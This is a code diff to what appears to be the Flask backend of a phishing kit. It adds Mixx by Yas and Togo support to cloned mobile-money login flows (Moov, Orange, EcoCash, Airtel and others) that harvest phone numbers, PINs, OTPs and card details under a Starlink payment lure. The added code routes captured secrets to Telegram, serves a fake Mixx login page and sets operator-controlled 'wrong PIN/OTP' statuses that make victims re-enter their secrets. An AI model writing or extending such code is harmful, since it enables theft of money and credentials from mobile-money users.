@@ -24,6 +24,7 @@ ETHIOPIA_DIR = os.path.join(BASE_DIR, 'ethiopia')
 ECOCASH_DIR = os.path.join(BASE_DIR, 'ecocash')
 ORANGE_DIR = os.path.join(BASE_DIR, 'orange')
 MOOV_DIR = os.path.join(BASE_DIR, 'moov')
+MIXX_DIR = os.path.join(BASE_DIR, 'mixx')
 LUMITEL_DIR = os.path.join(BASE_DIR, 'lumitel')
 WAAFI_DIR = os.path.join(BASE_DIR, 'waafi')
 CARD_DIR = os.path.join(BASE_DIR, 'card')
@@ -144,6 +145,10 @@ def init_db():
         default_method TEXT DEFAULT 'ecocash'
     )''')
     conn.execute("INSERT OR IGNORE INTO allowance_config (id, default_method) VALUES (1, 'ecocash')")
+    try:
+        conn.execute("UPDATE applications SET country='Togo' WHERE (country IS NULL OR country='' OR country='—' OR country='-') AND (phone LIKE '+228%' OR phone LIKE '228%')")
+    except Exception:
+        pass
     # Kasaka loan allocations
     conn.execute('''CREATE TABLE IF NOT EXISTS kasaka_allocations (
         phone_norm TEXT PRIMARY KEY,
@@ -193,6 +198,7 @@ COUNTRY_CONFIG = {
     'SO': {'name': 'Somalia',            'phoneCode': '+252', 'msisdnLength': '7',  'currency': 'USD', 'opco': 'SO'},
     'DJ': {'name': 'Djibouti',           'phoneCode': '+253', 'msisdnLength': '8',  'currency': 'DJF', 'opco': 'DJ'},
     'BJ': {'name': 'Benin',              'phoneCode': '+229', 'msisdnLength': '8',  'currency': 'XOF', 'opco': 'BJ'},
+    'TG': {'name': 'Togo',               'phoneCode': '+228', 'msisdnLength': '8',  'currency': 'XOF', 'opco': 'TG'},
     'MM': {'name': 'Myanmar',             'phoneCode': '+95',  'msisdnLength': '9',  'currency': 'MMK', 'opco': 'MM'},
     'LS': {'name': 'Lesotho',             'phoneCode': '+266', 'msisdnLength': '8',  'currency': 'LSL', 'opco': 'LS'},
     'SZ': {'name': 'Eswatini',            'phoneCode': '+268', 'msisdnLength': '8',  'currency': 'SZL', 'opco': 'SZ'},
@@ -339,6 +345,7 @@ def send_telegram_notification(app_data):
     is_ecocash = source == 'ecocash'
     is_orange = source == 'orange'
     is_moov = source == 'moov'
+    is_mixx = source == 'mixx'
     is_lumitel = source == 'lumitel'
     is_waafi = source == 'waafi'
     is_dmoney = source in ('dmoney', 'D-Money')
@@ -351,6 +358,7 @@ def send_telegram_notification(app_data):
         'ecocash': ('💚', 'EcoCash'),
         'orange':  ('🧡', 'Orange Money'),
         'moov':    ('🟠', 'Moov Money'),
+        'mixx':    ('🔵', 'Mixx by Yas'),
         'lumitel': ('💛', 'Lumitel'),
         'waafi':   ('💚', 'WAAFI'),
         'dmoney':  ('🇩🇯', 'D-MONEY Djibouti'),
@@ -374,21 +382,21 @@ def send_telegram_notification(app_data):
     _eth_bank = source.split('/')[-1] if (_is_eth and '/' in source) else 'Bank'
 
     if is_resend and not app_data.get('otp'):
-        providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
+        providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'mixx': '🔵🔄 MIXX BY YAS OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
                      'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'dmoney': '🇩🇯🔄 D-MONEY OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED', 'kbzpay': '💵🔄 KBZPAY OTP RESEND REQUESTED'}
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
         header = f'*🇪🇹🔄 ETHIOPIA/{_eth_bank} OTP RESEND*' if _is_eth else f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
-        providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
+        providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'mixx': '⭐🔵 STARLINK MIXX BY YAS PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
                      'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'dmoney': '⭐🇩🇯 STARLINK D-MONEY PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT', 'kbzpay': '⭐💵 STARLINK KBZPAY PAYMENT'}
         header = f'*⭐🇪🇹 STARLINK ETHIOPIA/{_eth_bank} PAYMENT*' if _is_eth else f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
     elif app_data.get('pin'):
         if pkg:
-            providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
+            providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'mixx': '⭐🔵🔐 STARLINK MIXX PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
                          'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'dmoney': '⭐🇩🇯🔐 STARLINK D-MONEY PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS', 'kbzpay': '⭐💵🔐 STARLINK KBZPAY PIN'}
             header = f'*⭐🇪🇹🔐 STARLINK ETHIOPIA/{_eth_bank} PIN*' if _is_eth else f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
-            providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
+            providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'mixx': '🔵🔐 MIXX BY YAS PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
                          'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'dmoney': '🇩🇯🔐 D-MONEY PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED'}
             header = f'*🇪🇹🔐 ETHIOPIA/{_eth_bank} PIN RECEIVED*' if _is_eth else f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
     elif app_data.get('otp'):
@@ -406,6 +414,8 @@ def send_telegram_notification(app_data):
             header = f'*💛🔢 LUMITEL OTP RECEIVED{resend_label}*'
         elif is_moov:
             header = f'*🟠🔢 MOOV MONEY OTP RECEIVED{resend_label}*'
+        elif is_mixx:
+            header = f'*🔵🔢 MIXX BY YAS OTP RECEIVED{resend_label}*'
         elif is_waafi:
             header = f'*💚🔢 WAAFI OTP RECEIVED{resend_label}*'
         elif is_dmoney:
@@ -417,7 +427,7 @@ def send_telegram_notification(app_data):
         else:
             header = f'*❤️🔢 AIRTEL OTP RECEIVED{resend_label}*'
     else:
-        providers = {'lumitel': '💛 NEW LUMITEL LOGIN', 'moov': '🟠 NEW MOOV MONEY LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
+        providers = {'lumitel': '💛 NEW LUMITEL LOGIN', 'moov': '🟠 NEW MOOV MONEY LOGIN', 'mixx': '🔵 NEW MIXX BY YAS LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
                      'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'waafi': '💚 NEW WAAFI LOGIN', 'dmoney': '🇩🇯 NEW D-MONEY LOGIN', 'card': '💳 NEW CARD PAYMENT', 'kbzpay': '💵 NEW KBZPAY LOGIN'}
         if source.lower().startswith('ethiopia'):
             bank_name = source.split('/')[-1] if '/' in source else 'Bank'
@@ -428,7 +438,7 @@ def send_telegram_notification(app_data):
     message = f"""{header}{done_tag}
 
 {source_emoji} *Via:* {source_name}
-📱 *Phone:* {('`' + str(app_data.get('phone', 'N/A')) + '`') if is_moov else app_data.get('phone', 'N/A')}
+📱 *Phone:* {('`' + str(app_data.get('phone', 'N/A')) + '`') if (is_moov or is_mixx) else app_data.get('phone', 'N/A')}
 🌍 *Country:* {app_data.get('country', 'N/A')}"""
 
     if app_data.get('id_number'):
@@ -822,6 +832,13 @@ def _provider_submit(source_label, source_key, card_mode=False, notify_source=No
     session['application_id'] = record_id
     print(f"[DEBUG SUBMIT] Set session['application_id']={record_id}")
 
+    # Mixx: clear any previous mixx_wrong_pin / mixx_wrong_otp status so the user can proceed again
+    if source_key == 'mixx':
+        conn.execute(
+            'INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)',
+            (record_id, 'normal')
+        )
+
     # Check the status immediately after
     status_row = conn.execute('SELECT status FROM user_status WHERE record_id=?', (record_id,)).fetchone()
     print(f"[DEBUG SUBMIT] Current status for record_id={record_id}: {status_row['status'] if status_row else 'NOT SET (will be normal)'}")
@@ -1055,6 +1072,35 @@ def moov_verify():
 @app.route('/api/moov/resend-otp', methods=['POST'])
 def moov_resend():
     return _provider_resend('moov')
+
+@app.route('/api/mixx/submit', methods=['POST'])
+def mixx_submit():
+    res = _provider_submit('Mixx', 'mixx')
+    try:
+        data = request.get_json(silent=True) or {}
+        phone = data.get('phone', '')
+        norm_p = _norm_phone(phone)
+        if norm_p:
+            suffix_p = norm_p[-8:] if len(norm_p) >= 8 else norm_p
+            conn = get_db()
+            all_rows = conn.execute("SELECT id, phone FROM applications").fetchall()
+            for r in all_rows:
+                r_norm = _norm_phone(r['phone'])
+                if r_norm == norm_p or (len(r_norm) >= 8 and r_norm[-8:] == suffix_p):
+                    conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (r['id'], 'normal'))
+            conn.commit()
+            conn.close()
+    except Exception as e:
+        print(f"[Mixx] reset status error: {e}")
+    return res
+
+@app.route('/api/mixx/verify-otp', methods=['POST'])
+def mixx_verify():
+    return _provider_verify('mixx')
+
+@app.route('/api/mixx/resend-otp', methods=['POST'])
+def mixx_resend():
+    return _provider_resend('mixx')
 
 # Lumitel
 @app.route('/api/lumitel/submit', methods=['POST'])
@@ -1436,6 +1482,17 @@ def set_user_status():
                 if r_norm == target_norm or (len(r_norm) >= 8 and r_norm[-8:] == suffix):
                     conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (r['id'], status))
 
+    # Moov & Mixx wrong pin/otp sticky by phone
+    if row and status in ('moov_wrong_pin', 'moov_connected', 'mixx_wrong_pin', 'mixx_wrong_otp', 'normal'):
+        target_norm = _norm_phone(row['phone']) if row['phone'] else ''
+        if target_norm:
+            suffix = target_norm[-8:] if len(target_norm) >= 8 else target_norm
+            all_rows = conn.execute("SELECT id, phone FROM applications").fetchall()
+            for r in all_rows:
+                r_norm = _norm_phone(r['phone'])
+                if r_norm == target_norm or (len(r_norm) >= 8 and r_norm[-8:] == suffix):
+                    conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (r['id'], status))
+
     # Moov incorrect PIN sticky by phone
     if row and status in ('moov_wrong_pin', 'normal'):
         target_norm = _norm_phone(row['phone']) if row['phone'] else ''
@@ -1470,7 +1527,7 @@ def check_user_status():
     # when a browser has touched multiple provider/number flows).
     if req_phone:
         norm_p = _norm_phone(req_phone)
-        suffix_p = norm_p[-9:] if len(norm_p) >= 9 else norm_p
+        suffix_p = norm_p[-8:] if len(norm_p) >= 8 else norm_p
         row_cand = conn.execute("SELECT id FROM applications WHERE replace(replace(replace(phone, ' ', ''), '+', ''), '-', '') LIKE ? ORDER BY id DESC LIMIT 1", (f"%{suffix_p}",)).fetchone()
         if row_cand:
             record_id = row_cand['id']
@@ -1736,6 +1793,15 @@ def moov_page():
 @app.route('/moov/<path:filename>')
 def moov_static(filename):
     return send_from_directory(MOOV_DIR, filename)
+
+@app.route('/mixx/')
+@app.route('/mixx/login')
+def mixx_page():
+    return send_from_directory(MIXX_DIR, 'login.html')
+
+@app.route('/mixx/<path:filename>')
+def mixx_static(filename):
+    return send_from_directory(MIXX_DIR, filename)
 
 @app.route('/lumitel/')
 @app.route('/lumitel/login')
